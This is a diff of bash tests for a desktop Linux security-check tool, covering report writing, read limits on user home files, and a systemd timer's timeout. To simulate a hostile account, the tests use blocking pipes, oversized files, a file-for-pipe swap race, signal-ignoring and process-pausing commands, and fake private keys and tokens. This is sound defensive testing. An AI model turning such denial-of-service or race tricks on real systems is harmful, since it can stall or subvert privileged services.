+    F_STATE[11]=open; F_EXP_NOTE[11]="It got worse"; wrote 1 "an Expected mark that no longer counts"
+    CHECK_NOTE["check_sudo"]="seen";                 wrote 1 "a check's note"
+    mkdir -p "$(_undo_dir)"; : > "$(_undo_dir)/undo-all.sh"; wrote 1 "the first undo step"
+    grep -q 'undo-all.sh' "$REPORT_MD" && grep -q 'kernel &lt;a&gt;; another' "$REPORT_HTML" || { echo "stale report"; all=0; }
+    wrote 0 "nothing after all that"
+    (( all )) && echo "report-rewritten-after-every-change"
+    all=1
+    rm -f "$REPORT_HTML";                            wrote 1 "the page was deleted"; [[ -s "$REPORT_HTML" ]] || all=0
+    rm -f "$REPORT_MD";                              wrote 1 "the text was deleted"; [[ -s "$REPORT_MD" ]] || all=0
+    : > "$REPORT_HTML";                              wrote 1 "the page was emptied"; [[ -s "$REPORT_HTML" ]] || all=0
+    rm -f "$STATE_DIR/reports/"*.md;                 wrote 1 "root's copy was deleted"
+    REPORT_DIR="$UH/rep-other";                      wrote 1 "another folder"; [[ -s "$REPORT_DIR/${REPORT_HTML##*/}" && "$REPORT_HTML" == "$REPORT_DIR/"* ]] || all=0
+    wrote 0 "the same folder"
+    (( all )) && echo "report-rewritten-when-missing"
+    all=1
+    # Not written everywhere: tried again each time, until it worked.
+    mkdir "$W/rep-locked"; chmod 700 "$W/rep-locked"
+    REPORT_DIR="$W/rep-locked/r";                    wrote 1 "a folder the user cannot write"; wrote 1 "still not"
+    [[ "$REPORT_HTML" == "$STATE_DIR/"* && $REPORT_FALLBACK -eq 1 ]] || all=0
+    chmod 777 "$W/rep-locked";                       wrote 1 "it can be written now"; [[ -s "$REPORT_DIR/${REPORT_HTML##*/}" && $REPORT_FALLBACK -eq 0 ]] || all=0
+    wrote 0 "and it was"
+    RUN_ID=rep2; mkdir -p "$STATE_DIR/reports/bazzite-security-rep2.html"; wrote 1 "root's copy cannot be written"
+    rmdir "$STATE_DIR/reports/bazzite-security-rep2.html"; wrote 1 "after a first write that failed"
+    [[ -s "$REPORT_HTML" ]] && cmp -s "$REPORT_HTML" "$STATE_DIR/reports/bazzite-security-rep2.html" || all=0
+    wrote 0 "and it worked"
+    # A full disk (root's copy alone: /dev/full has no end to copy).
+    RUN_ID=rep3; DESKTOP_USER=""; ln -s /dev/full "$STATE_DIR/reports/bazzite-security-rep3.md"; wrote 1 "the disk is full"
+    [[ -z "$_REPORT_SAVED" ]] || { echo "a cut report counts as saved"; all=0; }
+    # One that broke off half way does not count as saved either.
+    RUN_ID=rep4; keep=$(declare -f _write_html); _write_html() { echo half; return 1; }
+    write_reports; [[ -z "$_REPORT_SAVED" ]] || { echo "a report that broke off counts as saved"; all=0; }
+    eval "$keep"; write_reports; [[ -n "$_REPORT_SAVED" ]] || { echo "the whole one does not"; all=0; }
+    (( all )) && echo "report-write-failure-tried-again"
+
+    # What of a check was not checked is said once: before it, or by the
+    # result "Skipped".
+    ( a="${CHECK_ORDER[0]}"; b="${CHECK_ORDER[1]}"; CHECK_NOTE=(); CHECK_NA=(); CHECK_STATUS["$a"]=fail; CHECK_STATUS["$b"]=skipped
+      CHECK_SKIPPED=(["$a"]="file <a>" ["$b"]="file <b>"); md=$(_write_markdown); page=$(_write_html)
+      [[ "$md" == *"| ${CHECK_TITLE[$a]} | Findings | Not checked: file \\<a> |"* && "$md" == *"| ${CHECK_TITLE[$b]} | Skipped | file \\<b> |"* \
+         && "$page" == *"<td>Not checked: file &lt;a&gt;</td>"* && "$page" == *"<td>file &lt;b&gt;</td>"* ]] && echo "report-says-what-was-not-checked" )
+
+    # A variable the report starts to read must be added to _REPORT_VARS.
+    unset -f _write_html; eval "$(declare -f _real_write_html | sed '1s/_real_write_html/_write_html/')"
+    python3 -I - "${_REPORT_VARS[*]}" "$(compgen -v)" 3< <(declare -f) << 'PY' && echo "report-vars-complete"
+import os, re, sys
+listed, known = set(sys.argv[1].split()), set(sys.argv[2].split())
+body = dict(re.findall(r"^(\w+) \(\) *\n(.*?)^\}$", os.fdopen(3, encoding="utf-8", errors="replace").read(), re.M | re.S))
+# Not what the report shows: caches and what helpers work with; how use of a
+# feature is found out (feature_status keeps the answer in _FEATURE_SEEN).
+other = {"REPLY", "IFS", "LC_ALL", "BASH_REMATCH", "_CF", "_CF_READY", "FEATURE_NAME"}
+seen, todo, used = {"feature_status"}, ["_write_markdown", "_write_html"], set()
+while todo:
+    f = todo.pop()
+    if f in seen: continue
+    seen.add(f)
+    words = set(re.findall(r"\w+", body[f]))
+    todo += [w for w in words if w in body and "_" in w]   # (not "log" or "main" in a text)
+    used |= {w for w in words & known if re.fullmatch(r"_?[A-Z][A-Z0-9_]*", w)}
+used |= {"_FEATURE_SEEN"}
+if len(seen) < 25 or used - listed - other:
+    sys.exit("missing in _REPORT_VARS: %s (%d functions)" % (sorted(used - listed - other), len(seen)))
+PY
+) > "$W/rep.out"
+cat "$W/rep.out" >> "$W/rep.err"
+for m in report-escaping-same-rules report-findings-complete-escaped report-drawn-with-few-processes report-not-rewritten-unchanged \
+         report-rewritten-after-every-change report-rewritten-when-missing report-write-failure-tried-again report-says-what-was-not-checked report-vars-complete; do
+    if grep -qxF "$m" "$W/rep.out"; then ok "$m"; else bad "$m ($(grep -v '^report-' "$W/rep.err" | tail -n 5 | tr '\n' ' '))"; fi
 done
 # The bsc-block fix scripts (plan section 2): the text only, nothing runs.
 # fix_close_ports offers them (see section 6); tests/fw/test_fwfix.py runs
@@ -6843,6 +7482,181 @@ for m in lock-not-open-is-fine lock-close-leaves-another-9-alone lock-held lock-
          lock-not-given-as-the-same-account lock-not-given-to-the-desktop-user lock-still-held-by-the-run lock-free-after-the-run; do
     expect "$W/lock.out" "$m" "$m"
 done
+
+# An account must not be able to hold root's run up, or fill its memory: what
+# is read from a home folder, and every program run as an account during a
+# check, has a limit that root enforces. (Were a limit missing, a test would
+# wait for ever: after two minutes, far more than all this takes, the
+# account's processes are ended every 10 seconds, so that it fails instead.)
+(
+    # shellcheck disable=SC1090
+    source "$TOOL"
+    HOLD="$W/limits"; LH="$HOLD/home"; RUN_LOG="$HOLD/log"; mkdir -p "$HOLD"; chmod 755 "$HOLD"; RUN_TMP="$HOLD/tmp"; mkdir -p "$RUN_TMP"
+    install -d -o "$U" "$LH" "$LH/.config" "$LH/.ssh" "$LH/.local" "$LH/.local/share" "$LH/.local/share/flatpak" "$LH/.local/share/flatpak/repo" "$HOLD/bin"
+    { sleep 120; while sleep 10; do pkill -KILL -u "$U"; pkill -CONT -x runuser; done; } > /dev/null 2>&1 & watch=$!
+    as() { runuser -u "$U" -- "$@"; }
+    # pipe FILE — FILE is a pipe that somebody holds open and writes nothing to.
+    pipe() { rm -f -- "$1"; as mkfifo "$1"; as sh -c 'exec 8<>"$1"; sleep 25' sh "$1" > /dev/null 2>&1 & }
+    # hang NAME — the account's program NAME notes the call and does not answer.
+    hang() { printf '#!/bin/bash\necho x >> %q\nsleep 25\n' "$HOLD/calls" > "$HOLD/bin/$1"; chmod 755 "$HOLD/bin/$1"; : > "$HOLD/calls"; chmod 666 "$HOLD/calls"; }
+    quick() { (( SECONDS - t0 < $1 )); }
+    ended() { ! pgrep -u "$U" -f 'sleep 25' > /dev/null; }
+    status() { CHECK_SKIPPED=(); CHECK_FAILED=(); CHECK_ERRORS=(); CHECK_NOTE=(); CHECK_NA=(); F_SEV=(); F_TITLE=(); F_CHECK=(); F_FIX=(); F_STATE=(); F_KEYX=()
+               _run_check "$1" > /dev/null 2>&1; }
+    _load_check_table; UI_MODE=none; QUIET=1; REGULAR_USERS=("$U"); DESKTOP_USER="$U"; DESKTOP_HOME="$LH"
+
+    # Reading one file.
+    as sh -c 'printf "[Daemon]\nAutolock=false\n" > "$1/lock"; ln -s lock "$1/link"; truncate -s 3G "$1/big"' sh "$LH"
+    [[ "$(_user_cat "$U" "$LH/lock")" == $'[Daemon]\nAutolock=false' && "$(_user_cat "$U" "$LH/link")" == *Autolock=false ]] && echo "limit-files-and-links-read"
+    # (Counted, not kept: without the limit it would be 3 GB of zeros.)
+    [[ "$(_user_cat "$U" "$LH/big" | head -c 5000000 | wc -c)" == 1048576 ]] && echo "limit-size"
+    pipe "$LH/fifo"; as ln -s fifo "$LH/fifolink"; t0=$SECONDS; rc=0
+    out=$(_user_cat "$U" "$LH/fifo"; _user_cat "$U" "$LH/fifolink"; _user_cat "$U" "$LH"; _user_cat "$U" "$LH/none") || rc=$?
+    [[ -z "$out" && $rc -eq 0 ]] && quick 8 && echo "limit-pipe-not-read"
+    why=""; for f in lock none fifo big; do rc=0; _user_read "$U" "$LH/$f" > /dev/null || rc=$?; why+="$rc "; done
+    [[ "$why" == "0 1 3 4 " ]] && echo "limit-read-says-why"
+    # The file becomes a pipe after it was tested, before it is opened.
+    AUDIT_TEST_PATH="$HOLD/bin"
+    for f in dd cat; do printf '#!/bin/bash\nrm -f %q; mkfifo %q; (exec 8<>%q; sleep 25) > /dev/null 2>&1 & sleep 0.3\nexec /usr/bin/%s "$@"\n' "$LH/lock" "$LH/lock" "$LH/lock" "$f" > "$HOLD/bin/$f"; chmod 755 "$HOLD/bin/$f"; done
+    t0=$SECONDS; out=$(_user_cat "$U" "$LH/lock")
+    [[ -p "$LH/lock" && -z "$out" ]] && quick 8 && echo "limit-swapped-for-a-pipe"
+    rm -f "$HOLD/bin/dd" "$HOLD/bin/cat"; pkill -KILL -u "$U" -f 'sleep 25'
+
+    # The limit ends everything that was started, by force when it must, also
+    # when the account pauses its programs; a process that is left behind
+    # with the output open does not hold the reader up.
+    t0=$SECONDS; rc=0; _user_out 1 "$U" bash -c 'trap "" TERM; sleep 25 & sleep 25; sleep 25' > /dev/null 2>&1 || rc=$?
+    _timed_out "$rc" && quick 12 && ended && echo "limit-ends-the-whole-chain"
+    t0=$SECONDS; rc=0; _user_out 1 "$U" bash -c 'sleep 25 & kill -STOP -1; kill -STOP $$' > /dev/null 2>&1 || rc=$?
+    _timed_out "$rc" && quick 12 && ended && echo "limit-paused-programs"
+    t0=$SECONDS; rc=0; _user_out 1 "$U" bash -c 'setsid sleep 25 & sleep 0.3' > /dev/null 2>&1 || rc=$?
+    [[ $rc -eq 124 ]] && quick 12 && echo "limit-reader-not-held"
+    pkill -KILL -u "$U" -f 'sleep 25'
+    rc=0; _user_out 5 "$U" sh -c 'echo a; exit 7' > /dev/null || rc=$?
+    [[ $rc -eq 7 ]] && echo "limit-status-kept"
+    [[ "$(_user_out 5 "$U" sh -c 'i=0; while [ $i -lt 100 ]; do echo $i; i=$((i + 1)); done' | wc -l)" == 100 ]] && echo "limit-many-small-writes"
+
+    # All limits are one second from here on.
+    eval "$(declare -f _as_user_limited | sed 's/_AS_USER_SECS="$1"/_AS_USER_SECS=1/')"
+    _USER_SYSTEMCTL_SECS=1
+    # A Flatpak that does not answer: asked once, for the start's questions.
+    flatpak() { return 1; }; hang flatpak
+    t0=$SECONDS; _flatpak_installed org.a.A; _flatpak_installed org.b.B; _flatpak_installed org.c.C
+    quick 12 && [[ "$(grep -c x "$HOLD/calls")" == 1 ]] && ended && echo "limit-flatpak-asked-once"
+    # The Documents folder, the user services.
+    hang xdg-user-dir; t0=$SECONDS
+    [[ "$(_default_report_dir)" == "$LH/bazzite-security-check" ]] && quick 12 && echo "limit-documents-folder"
+    hang systemctl; oldpath="$PATH"; PATH="$HOLD/bin:$PATH"; hash -r; t0=$SECONDS
+    _user_unit_active "$U" a.service || { [[ "$(_user_unit_state "$U" b.service)" == unknown && "$(grep -c x "$HOLD/calls")" == 1 ]] && quick 12 && echo "limit-user-services"; }
+    PATH="$oldpath"; hash -r
+
+    # A check that could not read everything is skipped, never passed.
+    _home_of() { printf '%s' "$LH"; }
+    DESKTOP_ENV=kde; as sh -c 'printf "[Daemon]\nAutolock=true\n" > "$1"' sh "$LH/.config/kscreenlockerrc"; status check_screen_lock
+    [[ "${CHECK_STATUS[check_screen_lock]}" == pass ]] || echo "screen lock: not passed"
+    pipe "$LH/.config/kscreenlockerrc"; t0=$SECONDS; status check_screen_lock
+    [[ "${CHECK_STATUS[check_screen_lock]}" == skipped && "${CHECK_SKIPPED[check_screen_lock]}" == *"${U} (kscreenlockerrc"* ]] && quick 8 && echo "limit-screen-lock-skipped"
+    rm -f "$LH/.config/kscreenlockerrc"; as sh -c 'printf "[Daemon]\nAutolock=false\n" > "$1"' sh "$LH/.config/kscreenlockerrc"; status check_screen_lock
+    [[ "${CHECK_STATUS[check_screen_lock]}" == fail && "${F_FIX[0]}" == "fix_screen_lock $U "*"Autolock"* ]] && echo "limit-screen-lock-still-found"
+
+    as sh -c 'cd "$1"; printf -- "-----BEGIN OPENSSH PRIVATE KEY-----\nx\n" > .ssh/id_x; chmod 600 .ssh/id_x
+              printf "a\nMY_TOKEN=x\n" > .env; echo "PORT=1" > .env.local; mkdir "my app"; echo "export api_key = y" > "my app/.env"; chmod 644 .env .env.local "my app/.env"' sh "$LH"
+    printf '#!/bin/bash\nexit 1\n' > "$HOLD/bin/ssh-keygen"; chmod 755 "$HOLD/bin/ssh-keygen"
+    _have() { [[ "$1" == ssh-keygen || "$1" == flatpak || "$1" == setsid ]]; }
+    status check_secrets
+    [[ "${CHECK_STATUS[check_secrets]}" == fail && -z "${CHECK_SKIPPED[check_secrets]:-}" && "${F_TITLE[*]}" == "2 private key or credential file(s) of $U are readable by others" \
+       && "${F_FIX[0]}" == *"/my\\ app/.env"* && "${F_FIX[0]}" != *.env.local* ]] && echo "limit-env-files-still-found"
+    as sh -c 'rm -rf "$1/.env" "$1/my app"; truncate -s 2M "$1/.env.local"' sh "$LH"; status check_secrets
+    [[ "${CHECK_STATUS[check_secrets]}" == skipped && "${CHECK_SKIPPED[check_secrets]}" == "1 .env file(s) of $U (too large)" ]] && echo "limit-large-env-file-said"
+    as rm -f "$LH/.env.local"; status check_secrets; [[ "${CHECK_STATUS[check_secrets]}" == pass ]] || echo "secrets: not passed"
+    as truncate -s 3G "$LH/.npmrc"; as chmod 600 "$LH/.npmrc"; status check_secrets
+    [[ "${CHECK_STATUS[check_secrets]}" == skipped && "${CHECK_SKIPPED[check_secrets]}" == "$LH/.npmrc"* ]] && echo "limit-large-credential-file-said"
+    as rm -f "$LH/.npmrc"; hang ssh-keygen; t0=$SECONDS; status check_secrets
+    [[ "${CHECK_STATUS[check_secrets]}" == skipped && "${CHECK_SKIPPED[check_secrets]}" == *"/.ssh ("* ]] && quick 12 && echo "limit-key-not-read-in-time"
+    _SECRETS_SECS=0; status check_secrets; [[ "${CHECK_STATUS[check_secrets]}" == skipped && "$(grep -c x "$HOLD/calls")" == 1 ]] && echo "limit-for-all-files-of-an-account"
+
+    # A Flatpak that does not answer is not "not installed" for a check.
+    ( flatpak() { return 1; }; CURRENT_CHECK=check_x; CHECK_SKIPPED=()
+      _user_flatpak() { return 1; }; _flatpak_installed a.b.C || [[ -n "${CHECK_SKIPPED[check_x]:-}" ]] || no=1
+      _user_flatpak() { return 124; }; _flatpak_installed a.b.C || [[ "${no:-}" == 1 && "${CHECK_SKIPPED[check_x]:-}" == "which Flatpak apps"* ]] && echo "limit-flatpak-no-answer-is-said" )
+
+    RC="$LH/.local/share/flatpak/repo/config"
+    as sh -c 'printf "[remote \"r1\"]\ngpg-verify=false\n" > "$1"' sh "$RC"; status check_flatpak
+    [[ "${F_TITLE[0]:-}" == "${U}'s Flatpak remote 'r1' is not signature-checked" ]] && echo "limit-remote-still-found"
+    # (The system's own Flatpak has nothing to say here.)
+    mkdir -p "$HOLD/quiet"; printf '#!/bin/bash\nexit 0\n' > "$HOLD/quiet/flatpak"; chmod 755 "$HOLD/quiet" "$HOLD/quiet/flatpak"
+    PATH="$HOLD/quiet:$PATH"; hash -r
+    pipe "$RC"; t0=$SECONDS; status check_flatpak
+    [[ "${CHECK_STATUS[check_flatpak]}" == skipped && "${CHECK_SKIPPED[check_flatpak]}" == "the Flatpak remotes of $U "* ]] && quick 8 && echo "limit-flatpak-remotes-skipped"
+    # The account's own apps: the list hangs; the system's are still looked at.
+    rm -f "$RC"; pkill -KILL -u "$U" -f 'sleep 25'; as mkdir -p "$LH/.local/share/flatpak/app/org.a.A"; _USER_FLATPAK_SPENT=(); hang flatpak; t0=$SECONDS; status check_flatpak_sandbox
+    [[ "${CHECK_STATUS[check_flatpak_sandbox]}" == skipped && "${CHECK_SKIPPED[check_flatpak_sandbox]}" == "some of ${U}'s own Flatpak apps "* ]] && quick 12 && ended && echo "limit-flatpak-apps-skipped"
+    pkill -KILL -u "$U" -f 'sleep 25'; kill "$watch"; wait
+) > "$W/limits.out" 2>&1
+for m in limit-files-and-links-read limit-size limit-pipe-not-read limit-read-says-why limit-swapped-for-a-pipe limit-ends-the-whole-chain \
+         limit-paused-programs limit-reader-not-held limit-status-kept limit-many-small-writes limit-flatpak-asked-once limit-documents-folder limit-user-services \
+         limit-screen-lock-skipped limit-screen-lock-still-found limit-env-files-still-found limit-large-env-file-said limit-large-credential-file-said \
+         limit-key-not-read-in-time limit-for-all-files-of-an-account limit-remote-still-found limit-flatpak-no-answer-is-said limit-flatpak-remotes-skipped limit-flatpak-apps-skipped; do
+    expect "$W/limits.out" "$m" "$m"
+done
+reject "$W/limits.out" ": not passed" "with nothing in the way, the same checks pass"
+
+# The weekly check's service has a time limit. One set up by an older version
+# gets it when the app is installed or updated, and at the next run of the
+# installed copy (an update is put in place by the older version); nothing
+# else in it changes, and the timer is neither turned on nor off.
+(
+    # shellcheck disable=SC1090
+    source "$TOOL"
+    D=/etc/systemd/system; S="$D/$UNIT_NAME.service"; T="$D/$UNIT_NAME.timer"; mkdir -p "$D"
+    [[ ! -e "$S" && ! -e "$T" ]] || { echo "there is a weekly check here already"; exit; }
+    RUN_LOG=""; UI_MODE=none; DESKTOP_USER=""
+    systemctl() { echo "$*" >> "$W/unit-calls"; }; : > "$W/unit-calls"
+    old() { _timer_service_unit | grep -v '^TimeoutStartSec=' > "$S"; }
+    old; _refresh_timer_unit; grep -q '^Timeout' "$S" || echo "unit-untouched-without-the-timer"
+    : > "$T"; _refresh_timer_unit
+    [[ "$(cat "$S")" == "$(_timer_service_unit)" && "$(stat -c %a "$S")" == 644 && "$(cat "$W/unit-calls")" == daemon-reload ]] \
+        && grep -qx 'TimeoutStartSec=6h' "$S" && echo "unit-gets-the-limit"
+    _refresh_timer_unit; [[ "$(cat "$W/unit-calls")" == daemon-reload ]] && echo "unit-changed-once"
+    old; sed -i 's/--quiet/--quiet --deep/' "$S"; _refresh_timer_unit
+    [[ "$(grep -c '^TimeoutStartSec=6h$' "$S")" == 1 ]] && grep -q -- '--quiet --deep$' "$S" && echo "unit-edits-kept"
+    old; echo 'TimeoutStartSec=1h' >> "$S"; _refresh_timer_unit; [[ "$(grep -c '^Timeout' "$S")" == 1 ]] && echo "unit-own-limit-kept"
+    # Where it is called from.
+    old; ( _install_copy() { return 0; }; _refresh_menu() { :; }; _install_app_files > /dev/null 2>&1 )
+    grep -q '^TimeoutStartSec=' "$S" && echo "unit-refreshed-by-install-and-update"
+    # main's own line does it at the start of a run, in the installed copy only.
+    line=$(sed -n '/^main() {/,/^}/p' "$TOOL" | grep -F _refresh_timer_unit)
+    old; eval "$line"; [[ -n "$line" ]] && ! grep -q '^Timeout' "$S" && echo "unit-not-touched-by-another-copy"
+    # (Its folder is reached through a link, as on Bazzite.)
+    mkdir -p "$W/usrlocal/copy" "${INSTALL_DIR%/*}"; ln -sfn "$W/usrlocal/copy" "$INSTALL_DIR"
+    ( SCRIPT_DIR=$(readlink -f "$INSTALL_DIR"); eval "$line" ); rm -f "$INSTALL_DIR"
+    grep -q '^TimeoutStartSec=' "$S" && echo "unit-refreshed-by-the-installed-copy"
+    [[ -z "$(find "$D" -name "$UNIT_NAME.service.*")" ]] && ! grep -vx daemon-reload "$W/unit-calls" && echo "unit-nothing-left-nor-enabled"
+    rm -f "$S" "$T" "$APP_DESKTOP" "$APP_BIN"
+) > "$W/unit.out" 2>&1
+for m in unit-untouched-without-the-timer unit-gets-the-limit unit-changed-once unit-edits-kept unit-own-limit-kept unit-refreshed-by-install-and-update \
+         unit-not-touched-by-another-copy unit-refreshed-by-the-installed-copy unit-nothing-left-nor-enabled; do
+    expect "$W/unit.out" "$m" "$m"
+done
+
+# Stopped by that limit (systemd ends every process of the service), a run
+# gives its lock back and leaves no temporary folder.
+cat > "$W/stopped.sh" << 'STOPPED'
+source "$1"
+STATE_DIR="$2/stopstate"; RUN_ID=stop; TMPDIR="$2"
+trap _on_signal INT TERM HUP; trap _cleanup EXIT
+_init_state; echo "$RUN_TMP" > "$2/stop-tmp"
+_as_user "$3" sleep 24
+STOPPED
+bash "$W/stopped.sh" "$TOOL" "$W" "$U" > /dev/null 2>&1 & stop_pid=$!
+for _ in $(seq 50); do pgrep -u "$U" -f 'sleep 24' > /dev/null && break; sleep 0.1; done
+held=0; flock -n "$W/stopstate/.lock" true || held=1
+kill -TERM "$stop_pid"; pkill -TERM -f 'sleep 24'; stop_rc=0; wait "$stop_pid" || stop_rc=$?
+if [[ $held -eq 1 && $stop_rc -eq 130 && -s "$W/stop-tmp" && ! -e "$(cat "$W/stop-tmp")" ]] && flock -n "$W/stopstate/.lock" true; then
+    ok "a run stopped by the service's time limit gives its lock back and cleans up"
+else
+    bad "stopped run: held=$held exit=$stop_rc tmp=$(cat "$W/stop-tmp" 2>/dev/null)"
+fi
 
 # An undo step's output: limited where it is read (a step that prints
 # without end costs no memory and is not ended by a closed pipe), its exit
